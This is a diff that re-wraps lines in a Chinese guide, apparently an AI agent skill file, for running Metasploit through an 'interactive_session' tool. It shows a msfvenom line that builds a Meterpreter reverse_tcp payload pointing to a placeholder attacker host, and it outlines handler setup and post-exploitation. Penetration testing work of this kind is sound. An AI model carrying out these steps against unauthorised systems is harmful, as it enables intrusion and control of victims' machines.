@@ -17,12 +17,15 @@ MSF 有两种调用方式，分别适合不同场景：
 | **一行式** (`msfconsole -q -x`) | 单次 exploit、漏洞检测、msfvenom | 直接 bash 执行 |
 | **交互式** (`interactive_session`) | Handler 监听、Meterpreter 会话、后渗透 | `interactive_session` MCP 工具 |
 
-一行式适合"发射后不管"的操作——执行完自动退出。但 handler 监听和 meterpreter 后渗透需要持续交互，一行式做不到（`-x` 执行完就退出了，`&` 后台化也无法读取输出）。这时用 `interactive_session` 启动一个持久 tmux 会话，就能随时发送命令、读取输出。
+一行式适合"发射后不管"的操作——执行完自动退出。但 handler 监听和 meterpreter 后渗透需要持续交互，一行式做不到（`-x`
+执行完就退出了，`&` 后台化也无法读取输出）。这时用 `interactive_session` 启动一个持久 tmux 会话，就能随时发送命令、读取输出。
 
 ## 参考资料
 
-- 常用 exploit 模块速查表和 payload 生成指南 → [references/msf-modules.md](references/msf-modules.md)
-- Meterpreter 会话、转发与自动化 → [references/meterpreter-operations.md](references/meterpreter-operations.md)
+- 常用 exploit 模块速查表和 payload 生成指南 →
+  [references/msf-modules.md](references/msf-modules.md)
+- Meterpreter 会话、转发与自动化 →
+  [references/meterpreter-operations.md](references/meterpreter-operations.md)
 
 ---
 
@@ -157,7 +160,8 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=ATTACKER LPORT=4444 -e x64
 
 ## Phase 5: Handler 模式（interactive_session）
 
-Handler 需要持续监听等待回连——一行式 `-x` 在执行完就退出了，无法维持监听。用 `interactive_session` 启动 msfconsole 交互会话来解决这个问题。
+Handler 需要持续监听等待回连——一行式 `-x` 在执行完就退出了，无法维持监听。用 `interactive_session` 启动
+msfconsole 交互会话来解决这个问题。
 
 ### 典型流程：生成 payload → 启动 handler → 投递 payload → 获取 session
 
@@ -214,7 +218,10 @@ interactive_session(action="start", session_name="msf_handler", command="msfcons
 
 ## Phase 6: 后渗透操作（interactive_session）
 
-获取 meterpreter session 后，通过 `interactive_session` 执行后渗透命令。meterpreter 是交互式 shell，只有在持久会话中才能充分使用。复杂的 session 管理、端口转发、SOCKS、Kiwi、resource script 和 multiple transports 见 [references/meterpreter-operations.md](references/meterpreter-operations.md)。
+获取 meterpreter session 后，通过 `interactive_session` 执行后渗透命令。meterpreter 是交互式
+shell，只有在持久会话中才能充分使用。复杂的 session 管理、端口转发、SOCKS、Kiwi、resource script 和 multiple
+transports 见
+[references/meterpreter-operations.md](references/meterpreter-operations.md)。
 
 ### 进入 session 并收集信息
 
